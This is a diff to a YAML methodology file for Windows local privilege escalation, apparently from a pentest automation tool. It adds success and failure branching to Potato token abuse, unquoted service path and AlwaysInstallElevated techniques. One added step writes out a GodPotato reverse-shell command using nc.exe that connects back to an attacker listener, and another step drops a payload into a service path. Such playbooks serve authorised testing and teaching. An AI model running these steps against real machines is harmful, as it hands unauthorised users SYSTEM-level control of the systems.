@@ -3,7 +3,10 @@ title: Windows Local Privilege Escalation
 kind: service
 category: privesc
 description: Comprehensive methodology for escalating privileges on Windows machines. Covers SeImpersonate (Potato attacks), Unquoted Service Paths, Modifiable Services, and AlwaysInstallElevated MSI.
-triggers: {}
+triggers:
+  requiresShell: true
+  os:
+    - windows
 tags:
   - windows
   - privesc
@@ -23,6 +26,8 @@ techniques:
       - SeBackupPrivilege             Back up files and directories             Disabled
     commonMistakes:
       - Ignoring `SeImpersonatePrivilege`; service accounts like `iis apppool\...` or `LOCAL SERVICE` almost always have it enabled.
+    ifSuccess: '`SeImpersonatePrivilege` is Enabled! Proceed directly to GodPotato / SweetPotato exploit.'
+    ifFailure: Token not present. Proceed to service and registry inspection.
     why: Token privileges like SeImpersonate/SeBackup/SeDebug are frequently abusable for SYSTEM; triage decides the escalation path.
     detection: whoami /priv itself is passive, but the follow-on abuse (token impersonation, LSASS access) is what EDR flags.
     references:
@@ -43,6 +48,8 @@ techniques:
       - nt authority\system
     commonMistakes:
       - 'Target OS version determines potato flavor: Windows 10/Server 2019+ use `GodPotato`, older use `JuicyPotato`.'
+    ifSuccess: 'Elevated to SYSTEM! Execute reverse shell: `GodPotato-NET4.exe -cmd "nc.exe {{LHOST|10.10.14.2}} 4444 -e cmd.exe"`'
+    ifFailure: Potato blocked. Check Unquoted Service Paths.
     why: SeImpersonatePrivilege lets a process impersonate a more-privileged token coerced from a local RPC/COM service, reaching SYSTEM.
     detection: Named-pipe/COM coercion plus a token-impersonation chain ending in a SYSTEM process — a well-known EDR detection.
     references:
@@ -61,6 +68,8 @@ techniques:
       - My Service    C:\Program Files\Custom App\service.exe    Auto
     commonMistakes:
       - Path must contain spaces (e.g. `Program Files`) without surrounding quotation marks.
+    ifSuccess: Unquoted path found! Drop payload at `C:\Program Files\Custom.exe` and restart service.
+    ifFailure: No unquoted paths. Check AlwaysInstallElevated registry keys.
     why: An unquoted service path with spaces lets Windows execute an attacker-planted binary earlier in the path, run as the service account.
     detection: A new executable appearing in a service path directory and service restart (7036/7045) events.
     references:
@@ -79,6 +88,8 @@ techniques:
       - '[Kali Listener: Connection received from {{TARGET}} -> NT AUTHORITY\SYSTEM]'
     commonMistakes:
       - Must be enabled in BOTH `HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer` AND `HKCU\...`.
+    ifSuccess: SYSTEM reverse shell received on Kali listener!
+    ifFailure: AlwaysInstallElevated not enabled. Check SAM registry backup dumps.
     why: When AlwaysInstallElevated is 1 in both HKLM and HKCU, the Windows Installer runs any MSI as SYSTEM, so a crafted MSI from a standard user escalates directly.
     detection: Msiexec installing an unsigned MSI from a user-writable path, spawning a child process as SYSTEM — anomalous installer parentage (event 1040/11707).
     references:
